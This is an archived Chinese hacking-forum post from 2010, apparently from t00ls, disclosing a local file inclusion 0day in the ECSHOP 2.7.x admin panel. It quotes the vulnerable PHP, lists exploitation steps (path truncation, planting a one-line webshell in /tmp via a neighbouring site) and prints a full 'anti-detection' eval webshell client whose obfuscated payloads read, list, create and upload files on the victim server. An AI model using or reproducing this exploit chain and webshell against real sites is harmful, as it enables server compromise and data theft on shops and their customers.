@@ -1,0 +1,340 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>贺friddy新婚，发布ECSHOP 2.7.X 后台鸡肋本地包含漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>贺friddy新婚，发布ECSHOP 2.7.X 后台鸡肋本地包含漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-05-16 22:22:05
+
+<br>
+
+浏览：3401
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">贺friddy新婚，发布ECSHOP 2.7.X 后台鸡肋本地包含漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-05-16 22:22:05</span>
+<span class="meta_comments"><a href="articles-1348.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">3401</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">今天5.16日，大好日子，Friddy牛新婚大喜，发个鸡肋0day庆祝下。晚上Sec@NJ的兄弟们再聚首参加friddy同学的婚礼，flashsky与alert7等前辈悉数到场，比较开心，喝了不少酒，希望大家以后多多聚会、交流:-(<br>
+<br>
+好了，这个小漏洞很鸡肋，去年除夕回家的火车上随便看代码看到的，因为是后台本地包含，一般用处不大，因为后台已经能够拿shell了，但对于极少数全站封死写权限的站点，还是小有点用处的~<br>
+<br>
+很简单的本地包含，稍微看下源码：<div id="code0"><pre><code class="php">...<br>
+<br>
+elseif ($_REQUEST['act'] == 'second')<br>
+{<br>
+&nbsp; &nbsp; admin_priv('shop_config');<br>
+<br>
+&nbsp; &nbsp; $shop_name = empty($_POST['shop_name']) ? '' : $_POST['shop_name'] ;<br>
+&nbsp; &nbsp; $shop_title = empty($_POST['shop_title']) ? '' : $_POST['shop_title'] ;<br>
+&nbsp; &nbsp; $shop_country = empty($_POST['shop_country']) ? '' : intval($_POST['shop_country']);<br>
+&nbsp; &nbsp; $shop_province = empty($_POST['shop_province']) ? '' : intval($_POST['shop_province']);<br>
+&nbsp; &nbsp; $shop_city = empty($_POST['shop_city']) ? '' : intval($_POST['shop_city']);<br>
+&nbsp; &nbsp; $shop_address = empty($_POST['shop_address']) ? '' : $_POST['shop_address'] ;<br>
+&nbsp; &nbsp; $shipping = empty($_POST['shipping']) ? '' : $_POST['shipping'];//无过滤，from [url]www.oldjun.com[/url]<br>
+<br>
+&nbsp; &nbsp; $payment = empty($_POST['payment']) ? '' : $_POST['payment'];<br>
+<br>
+...<br>
+<br>
+&nbsp; &nbsp; //设置配送方式<br>
+&nbsp; &nbsp; if(!empty($shipping))<br>
+&nbsp; &nbsp; {<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$set_modules = true;<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;include_once(ROOT_PATH . 'includes/modules/shipping/' . $shipping . '.php');//触发包含，from [url]www.oldjun.com[/url]<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$sql = "SELECT shipping_id FROM " .$ecs-&gt;table('shipping'). " WHERE shipping_code = '$shipping'";<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$shipping_id = $db-&gt;GetOne($sql);<br>
+<br>
+...</code></pre></div>利用方法：<br>
+1.GPC为off的条件下截断：<br>
+post提交shipping，包含任意可以上传或者写入的文件...<br>
+<br>
+2.其他条件下旁注包含（linux）：<br>
+a.旁注拿下同服务器一站；<br>
+b.写入1.php一句话shell入tmp目录；<br>
+c.然后包含之，简单的一句话木马利用源码（一句话免杀版客户端修改版本）：<div id="code1"><pre><code class="vb">&lt;HTML&gt;EVAL客户端&lt;HEAD&gt;<br>
+&lt;META content="text/html; charset=gb2312" http-equiv=Content-Type&gt;<br>
+&lt;META content="MSHTML 5.00.2614.3500" name=GENERATOR&gt;<br>
+&lt;style&gt;<br>
+&lt;!--<br>
+ td&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {font-size:8pt; color: #666666;font-family:Verdana}<br>
+ INPUT&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {font-size:9pt;BORDER-RIGHT: #cccccc 1px solid; BORDER-TOP: #cccccc 1px solid; BORDER-LEFT: #cccccc 1px solid; COLOR: #666666; BORDER-BOTTOM: #cccccc 1px solid; BACKGROUND-COLOR: #ffffff}<br>
+ textarea&nbsp; &nbsp; &nbsp; &nbsp; {font-size:9pt;BORDER-RIGHT: #cccccc 1px solid; BORDER-TOP: #cccccc 1px solid; BORDER-LEFT: #cccccc 1px solid; COLOR: #666666; BORDER-BOTTOM: #cccccc 1px solid; BACKGROUND-COLOR: #ffffff}&nbsp;&nbsp;<br>
+ select&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {font-size:9pt;BORDER-RIGHT: #cccccc 1px solid; BORDER-TOP: #cccccc 1px solid; BORDER-LEFT: #cccccc 1px solid; COLOR: #666666; BORDER-BOTTOM: #cccccc 1px solid; BACKGROUND-COLOR: #ffffff}&nbsp;&nbsp;<br>
+ BODY&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {font-size:9pt; color: #666666;font-family:Verdana; SCROLLBAR-FACE-COLOR: #ffffff; background color:#eeeeee;cursor:SCROLLBAR-HIGHLIGHT-COLOR: #ffffff; SCROLLBAR-SHADOW-COLOR: #aaaaaa; SCROLLBAR-3DLIGHT-COLOR: #aaaaaa; SCROLLBAR-ARROW-COLOR: #dddddd; SCROLLBAR-TRACK-COLOR: #ffffff; SCROLLBAR-DARKSHADOW-COLOR: #ffffff }<br>
+ a:link&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {text-decoration:none; color:#336699} <br>
+ a:visited&nbsp; &nbsp; &nbsp; &nbsp; {text-decoration:none; color:#336699} <br>
+ a:active&nbsp; &nbsp; &nbsp; &nbsp; {text-decoration:none; color:#336699} <br>
+ a:hover&nbsp; &nbsp; &nbsp; &nbsp; {COLOR: #b4c8d8; }<br>
+ .tb&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {BORDER-RIGHT: #cccccc 1px solid; BORDER-TOP: #cccccc 1px solid; BORDER-LEFT: #cccccc 1px solid; BORDER-BOTTOM: #cccccc 1px solid;background-color:#cccccc}<br>
+ .tb0&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {BORDER-RIGHT: #cccccc 1px solid; BORDER-TOP: #cccccc 1px solid; BORDER-LEFT: #cccccc 1px solid; BORDER-BOTTOM: #cccccc 1px solid;background-color:#fcfcfc}<br>
+ .tb1&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; {background-color:#ffffff} &lt;/style&gt;<br>
+--&gt;<br>
+&lt;/STYLE&gt;<br>
+&lt;/HEAD&gt;<br>
+&lt;BODY style="FONT-SIZE: 9pt" bgcolor="#cccccc"&gt;<br>
+&lt;CENTER style="cursor:hand;"&gt;<br>
+&lt;font color="#000080"&gt;<br>
+EVAL客户端&lt;/font&gt;&lt;FONT color=#ff3300&gt;内部版&lt;/font&gt;<br>
+&lt;/CENTER&gt;<br>
+&lt;hr size="1" color="#000080"&gt;<br>
+&lt;FORM ENCTYPE="multipart/form-data" name=frm method=post target=qq2&gt;<br>
+&lt;TABLE style="FONT-SIZE: 9pt"&gt;<br>
+&lt;TD width=750 height=10&gt;后门地址: &lt;INPUT style="BORDER-RIGHT: 1px solid; BORDER-TOP: 1px solid; FONT-SIZE: 9pt; BORDER-LEFT: 1px solid; BORDER-BOTTOM: 1px solid" size=80 value=http://127.0.0.1/oldjun/admin/index.php?act=second name=actions&gt; <br>
+后门密码: &lt;INPUT style="BORDER-RIGHT: 1px solid; BORDER-TOP: 1px solid; FONT-SIZE: 9pt; BORDER-LEFT: 1px solid; BORDER-BOTTOM: 1px solid" size=20 value=cmd name=para&gt;<br>
+&lt;br&gt;<br>
+包含相对路径:&lt;INPUT&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+style="BORDER-RIGHT: 1px solid; BORDER-TOP: 1px solid; FONT-SIZE: 9pt; BORDER-LEFT: 1px solid; BORDER-BOTTOM: 1px solid" <br>
+size=105 value=../../../../../../../../tmp/1 name=shipping&gt;&lt;/TD&gt;<br>
+&lt;/TABLE&gt;<br>
+<br>
+&lt;input type="hidden" name="evalcmd"&gt;<br>
+&lt;TABLE width=750 &gt;<br>
+&lt;TD bgcolor=#ffffff&gt;&lt;TABLE style="FONT-SIZE: 9pt" &gt;<br>
+&lt;tr width=200 height=10&gt;&lt;select onchange="showDiv(this.value);"&gt;<br>
+&lt;option value="digest" &gt;----基本功能列表----&lt;/option&gt;<br>
+&lt;option value="1" &gt;本程序目录&lt;/option&gt;<br>
+&lt;option value="2" &gt;PHPINFO()&lt;/option&gt;<br>
+&lt;option value="3" &gt;上传文件&lt;/option&gt;<br>
+&lt;option value="4" &gt;创建文件&lt;/option&gt;<br>
+&lt;option value="5" &gt;读取目录&lt;/option&gt;<br>
+&lt;option value="6" &gt;读取文件&lt;/option&gt;<br>
+&lt;/select&gt;&lt;/tr&gt;<br>
+&lt;tr height=260&gt;&lt;TD id="yunxing"&gt;&lt;FONT color=#ff3300&gt;EVAL服务端代码内部修改版&lt;/font&gt;&lt;TD&gt;&lt;/tr&gt;<br>
+&lt;/TABLE&gt;<br>
+<br>
+&lt;/td&gt;<br>
+&lt;td&gt;&lt;TABLE style="FONT-SIZE: 9pt"&gt;<br>
+&lt;IFRAME border=1 height=340 width=580 name=qq2 marginwidth=0 marginheight=0 vspace=0 src="about:blank" frameborder=no scrolling=auto&gt;&lt;/IFRAME&gt;<br>
+&lt;/TABLE&gt;<br>
+<br>
+&lt;/td&gt;<br>
+&lt;/table&gt;<br>
+<br>
+&lt;/form&gt;<br>
+<br>
+&lt;hr size="1" color="#000000"&gt;<br>
+&lt;CENTER&gt;<br>
+&lt;center&gt;<br>
+&lt;FONT color=#ff3300&gt;内部精简免杀版&lt;/font&gt;&lt;/center&gt;<br>
+&lt;/BODY&gt;&lt;/HTML&gt;<br>
+&lt;script language="javascript"&gt;function showDiv(selectvalue){<br>
+<br>
+switch(selectvalue) <br>
+{ <br>
+case "1":<br>
+yunxing.innerHTML="本程序目录&lt;br&gt;&lt;INPUT&nbsp; &nbsp;onclick='Javascipt:frm.evalcmd.name=frm.para.value;frm.evalcmd.value=\"echo dirname(__FILE__);\";frm.action=document.all.actions.value;frm.submit();frm.evalcmd.name=evalcmd' type=button value='提 交' name=Send&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;"<br>
+break;<br>
+case "2":<br>
+yunxing.innerHTML="PHPINFO()&lt;br&gt;"<br>
+yunxing.innerHTML+="&lt;INPUT&nbsp; &nbsp;onclick='Javascipt:frm.evalcmd.name=frm.para.value;frm.evalcmd.value=\"phpinfo();\";frm.action=document.all.actions.value;frm.submit();frm.evalcmd.name=evalcmd' type=button value='提 交' name=Send&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;" <br>
+break;<br>
+case "3": <br>
+yunxing.innerHTML="文件路径(不填为当前目录)&lt;br&gt;&lt;input type=text name='uploaddir' value='' size=24&gt;&lt;input NAME='newfile' TYPE='file' size=13&gt;&lt;br&gt;&lt;INPUT&nbsp; &nbsp;onclick='Javascipt:frm.evalcmd.name=frm.para.value;upfile();frm.action=document.all.actions.value;frm.submit();frm.evalcmd.name=evalcmd' type=button value='提 交' name=Send&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;"<br>
+break;<br>
+case "4": <br>
+yunxing.innerHTML="文件名:&lt;INPUT&nbsp; &nbsp;size=14 name=\"filen\"&gt;&lt;br&gt;文件内容:&lt;BR&gt;&lt;textarea rows=\"6\" name=\"filec\" cols=\"20\"&nbsp; &nbsp;&gt;&lt;/textarea&gt;&lt;br&gt;&lt;INPUT&nbsp; &nbsp;onclick='Javascipt:frm.evalcmd.name=frm.para.value;createfile();frm.action=document.all.actions.value;frm.submit();frm.evalcmd.name=evalcmd' type=button value='提 交' name=Send&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;"<br>
+break;<br>
+case "5": <br>
+yunxing.innerHTML="目录名:&lt;br&gt;&lt;INPUT&nbsp; &nbsp;size=24 name=\"duqu\"&gt;&lt;br&gt;&lt;INPUT&nbsp; &nbsp;onclick='Javascipt:frm.evalcmd.name=frm.para.value;readdir();frm.action=document.all.actions.value;frm.submit();frm.evalcmd.name=evalcmd' type=button value='提 交' name=Send&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;"<br>
+break;<br>
+case "6": <br>
+yunxing.innerHTML="文件名:&lt;br&gt;&lt;INPUT&nbsp; &nbsp;size=24 name=\"duqu\"&gt;&lt;br&gt;&lt;INPUT&nbsp; &nbsp;onclick='Javascipt:frm.evalcmd.name=frm.para.value;readfile();frm.action=document.all.actions.value;frm.submit();frm.evalcmd.name=evalcmd' type=button value='提 交' name=Send&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;&lt;br&gt;"<br>
+break;<br>
+} <br>
+}<br>
+<br>
+function readfile(){<br>
+frm.evalcmd.value="$filename="<br>
+frm.evalcmd.value+=duqu(frm.duqu.value)<br>
+frm.evalcmd.value+=";\n"<br>
+frm.evalcmd.value+="$s=chr(60).chr(112).chr(114).chr(101).chr(62);\n"<br>
+frm.evalcmd.value+="$e=chr(60).chr(47).chr(112).chr(114).chr(101).chr(62);\n"<br>
+frm.evalcmd.value+="$fp=@fopen($filename,r);\n"<br>
+frm.evalcmd.value+="$contents=@fread($fp, filesize($filename));\n"<br>
+frm.evalcmd.value+="@fclose($fp);\n"<br>
+frm.evalcmd.value+="$contents=htmlspecialchars($contents);\n"<br>
+frm.evalcmd.value+="echo $s.$contents.$e;\n"<br>
+}<br>
+function readdir(){<br>
+frm.evalcmd.value="$dir="<br>
+frm.evalcmd.value+=duqu(frm.duqu.value)<br>
+frm.evalcmd.value+=";\n"<br>
+frm.evalcmd.value+="$f = chr(60).chr(98).chr(114).chr(62);"<br>
+frm.evalcmd.value+="$dir=@dir($dir);"<br>
+frm.evalcmd.value+="if($dir) "<br>
+frm.evalcmd.value+="{"<br>
+frm.evalcmd.value+="&nbsp;&nbsp;echo path_______.$dir-&gt;path.$f;"<br>
+frm.evalcmd.value+="&nbsp;&nbsp;while($entry=$dir-&gt;read())"<br>
+frm.evalcmd.value+="&nbsp; &nbsp; &nbsp; &nbsp; {"<br>
+frm.evalcmd.value+=" echo ____.$entry.$f; "<br>
+frm.evalcmd.value+="&nbsp;&nbsp;}"<br>
+frm.evalcmd.value+="&nbsp;&nbsp;$dir-&gt;close();"<br>
+frm.evalcmd.value+="}"<br>
+frm.evalcmd.value+="else"<br>
+frm.evalcmd.value+="{echo 0;}"<br>
+}<br>
+<br>
+function createfile(){<br>
+frm.evalcmd.value="$filen="<br>
+frm.evalcmd.value+=duqu(frm.filen.value)<br>
+frm.evalcmd.value+=";\n"<br>
+frm.evalcmd.value+="$filec="<br>
+frm.evalcmd.value+=duqu(frm.filec.value)<br>
+frm.evalcmd.value+=";\n"<br>
+frm.evalcmd.value+="$a=chr(119);\n"<br>
+frm.evalcmd.value+="$fp=@fopen($filen,$a);\n"<br>
+frm.evalcmd.value+="$msg=@fwrite($fp,$filec);\n"<br>
+frm.evalcmd.value+="if($msg) echo chr(79).chr(75).chr(33);\n"<br>
+frm.evalcmd.value+="@fclose($fp);\n"<br>
+}<br>
+<br>
+function upfile(){<br>
+frm.evalcmd.value="$uploaddir="<br>
+frm.evalcmd.value+=duqu(frm.uploaddir.value)<br>
+frm.evalcmd.value+=";\n"<br>
+frm.evalcmd.value="if (strlen($uploaddir)&lt;1){\n"<br>
+frm.evalcmd.value+="$updir=$_FILES[newfile][name];}\n"<br>
+frm.evalcmd.value+="else{\n"<br>
+frm.evalcmd.value+="$updir=$uploaddir.chr(47).$_FILES[newfile][name];}\n"<br>
+frm.evalcmd.value+="if(@copy($_FILES[newfile][tmp_name],$updir)) echo upfile.chr(58).$updir.chr(32).chr(32).OK.chr(33);"<br>
+}<br>
+<br>
+&lt;/script&gt;<br>
+&lt;script &gt;function duqu(strcode){ <br>
+var duqu="";<br>
+for(i=1;i&lt;strcode.length;i++){<br>
+if(strcode.charCodeAt(i-1)&lt;256){<br>
+duqu+="chr("+strcode.charCodeAt(i-1)+").";<br>
+}<br>
+else<br>
+duqu+=strcode.charAt(i-1)+".";<br>
+}<br>
+if(strcode.charCodeAt(i-1)&lt;256){<br>
+duqu+="chr("+strcode.charCodeAt(strcode.length-1)+")";<br>
+}<br>
+else<br>
+duqu+=strcode.charAt(strcode.length-1);<br>
+return duqu<br>
+}<br>
+&lt;/script&gt;</code></pre></div>最近很多人喜欢争个首发，然后闹矛盾，你争我斗，圈子太浮躁...我菜，默默研究自己的东西，与世无争，希望大家也别来黑我！<br>
+<br>
+很多人看不起t00ls，但我觉得t00ls内部还是很和谐的，也是很强大的，我想说的是：别拿一堆鸡肋0day来bs t00ls，t00ls内部拿的出手的0day不比你的少，但何必比呢，同是做安全何必那么极端~我进入这个圈子时间很长，但无论拿站还是交流，都没参加过什么团队，除了东南网安的一些兄弟以外，没啥熟悉的黑客，但从t00ls认识了很多大牛，作为大牛，不一定要你技术多全面或者多牛，但至少RP够好，值得大家尊重你，t00ls核心群里的兄弟们都很不错~不像现在的某些所谓团队或者非主流黑客...不多说了:-)<br>
+<br>
+最后再次祝福Friddy同学新婚快乐，早生贵子~~~</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
